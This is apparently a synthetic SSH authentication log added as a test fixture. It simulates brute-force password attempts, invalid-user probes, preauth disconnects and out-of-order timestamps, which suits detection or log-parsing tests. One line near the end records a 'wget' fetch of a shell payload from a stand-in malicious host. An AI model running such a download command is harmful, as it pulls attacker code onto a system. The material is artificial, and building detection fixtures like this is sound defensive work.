@@ -1,0 +1,58 @@
+Dec 15 10:30:15 server sshd[1234]: Accepted password for user from 192.168.1.100 port 22 ssh2
+Dec 15 10:30:20 server sshd[1235]: Failed password for root from 10.0.0.50 port 22 ssh2
+Dec 15 10:30:25 server sshd[1236]: Failed password for admin from 10.0.0.50 port 22 ssh2
+Dec 15 10:30:30 server sshd[1237]: Failed password for root from 10.0.0.50 port 22 ssh2
+Dec 15 10:30:35 server sshd[1238]: Failed password for admin from 10.0.0.50 port 22 ssh2
+Dec 15 10:30:40 server sshd[1239]: Failed password for root from 10.0.0.50 port 22 ssh2
+Dec 15 10:30:45 server sshd[1240]: Accepted password for user from 192.168.1.101 port 22 ssh2
+Dec 15 10:31:00 server sshd[1241]: Invalid user hacker from 203.0.113.1 port 22 ssh2
+Dec 15 10:31:05 server sshd[1242]: Failed password for invalid user hacker from 203.0.113.1 port 22 ssh2
+Dec 15 10:31:10 server sshd[1243]: Failed password for invalid user hacker from 203.0.113.1 port 22 ssh2
+Dec 15 10:31:15 server sshd[1244]: Failed password for invalid user hacker from 203.0.113.1 port 22 ssh2
+Dec 15 10:31:20 server sshd[1245]: Failed password for invalid user hacker from 203.0.113.1 port 22 ssh2
+Dec 15 10:31:25 server sshd[1246]: Failed password for invalid user hacker from 203.0.113.1 port 22 ssh2
+Dec 15 10:31:30 server sshd[1247]: Accepted publickey for user from 192.168.1.102 port 22 ssh2
+Dec 15 10:32:00 server sshd[1248]: Connection closed by 10.0.0.50 port 22 [preauth]
+Dec 15 10:32:15 server sshd[1249]: Accepted password for user from 192.168.1.103 port 22 ssh2
+Dec 15 10:32:30 server sshd[1250]: Failed password for root from 172.16.0.10 port 22 ssh2
+Dec 15 10:32:35 server sshd[1251]: Failed password for root from 172.16.0.10 port 22 ssh2
+Dec 15 10:32:40 server sshd[1252]: Failed password for root from 172.16.0.10 port 22 ssh2
+Dec 15 10:32:45 server sshd[1253]: Accepted password for user from 192.168.1.104 port 22 ssh2
+Dec 15 11:00:00 server sshd[1300]: Accepted password for alice from 192.168.2.10 port 22 ssh2
+Dec 15 11:00:05 server sshd[1301]: Failed password for bob from 192.168.2.11 port 22 ssh2
+Dec 15 11:05:10 server sshd[1310]: Failed password for root from 10.10.10.50 port 22 ssh2
+Dec 15 11:05:15 server sshd[1311]: Failed password for admin from 10.10.10.50 port 22 ssh2
+Dec 15 11:05:20 server sshd[1312]: Failed password for root from 10.10.10.50 port 22 ssh2
+Dec 15 11:05:25 server sshd[1313]: Failed password for admin from 10.10.10.50 port 22 ssh2
+Dec 15 11:05:30 server sshd[1314]: Failed password for root from 10.10.10.50 port 22 ssh2
+Dec 15 11:10:00 server sshd[1320]: Invalid user test1 from 203.0.113.10 port 22 ssh2
+Dec 15 11:10:05 server sshd[1321]: Failed password for invalid user test1 from 203.0.113.10 port 22 ssh2
+Dec 15 11:10:10 server sshd[1322]: Invalid user guest from 203.0.113.10 port 22 ssh2
+Dec 15 11:15:00 server sshd[1330]: Connection closed by 198.51.100.5 port 22 [preauth]
+Dec 15 11:15:02 server sshd[1331]: Connection closed by 198.51.100.6 port 22 [preauth]
+Dec 15 11:15:04 server sshd[1332]: Connection closed by 198.51.100.7 port 22 [preauth]
+Dec 15 11:20:10 server sshd[1340]: Failed password for root from 10.0.0.99 port 22 ssh2
+Dec 15 11:20:15 server sshd[1341]: Accepted publickey for root from 10.0.0.99 port 22 ssh2
+Dec 15 11:25:00 server sshd[1350]: Accepted password for svcuser from 10.1.1.5 port 22 ssh2
+Dec 15 11:30:00 server sshd[1351]: Accepted password for svcuser from 10.1.2.20 port 22 ssh2
+Dec 15 11:35:00 server sshd[1360]: Connection closed by 203.0.113.55 port 22 [preauth]
+Dec 15 11:35:05 server sshd[1361]: Connection closed by 203.0.113.55 port 22 [preauth]
+Dec 15 11:35:10 server sshd[1362]: Connection closed by 203.0.113.55 port 22 [preauth]
+Dec 15 11:40:00 server sshd[1370]: Accepted password for alice from 198.51.100.20 port 22 ssh2
+Dec 15 11:40:05 server sshd[1371]: Accepted password for bob from 198.51.100.21 port 22 ssh2
+Dec 15 11:40:10 server sshd[1372]: Accepted password for carol from 198.51.100.22 port 22 ssh2
+Dec 15 11:45:00 server sshd[1380]: Failed password for admin from 198.51.100.30 port 22 ssh2
+Dec 15 11:45:05 server sshd[1381]: Failed password for admin from 198.51.100.30 port 22 ssh2
+Dec 15 11:45:10 server sshd[1382]: Failed password for admin from 198.51.100.30 port 22 ssh2
+Dec 15 11:50:00 server sshd[1390]: Accepted password for dave from 203.0.114.200 port 22 ssh2
+Dec 15 03:10:00 server sshd[1400]: Failed password for root from 10.10.10.200 port 22 ssh2
+Dec 15 03:10:05 server sshd[1401]: Failed password for root from 10.10.10.200 port 22 ssh2
+Dec 15 12:00:00 server sshd[1410]: CMD: wget http://malicious.example/payload.sh
+Dec 15 12:00:05 server sshd[1411]: File sent: /tmp/payload.sh from 198.51.100.77
+Dec 15 12:05:00 server sudo:    alice : TTY=pts/1 ; PWD=/home/alice ; USER=root ; COMMAND=/bin/systemctl restart sshd
+Dec 15 12:05:05 server sshd[1420]: Accepted password for alice from 192.168.2.10 port 22 ssh2
+Dec 15 08:00:00 server sshd[1500]: Failed password for root from 198.51.100.10 port 22 ssh2
+Dec 15 09:20:00 server sshd[1501]: Failed password for admin from 203.0.113.50 port 22 ssh2
+Dec 15 11:40:00 server sshd[1502]: Failed password for root from 198.51.100.10 port 22 ssh2
+Dec 15 12:10:00 server sshd[1600]: Accepted password for monitor from 10.0.254.5 port 22 ssh2
+Dec 15 12:10:30 server sshd[1601]: Accepted password for monitor from 10.0.254.5 port 22 ssh2
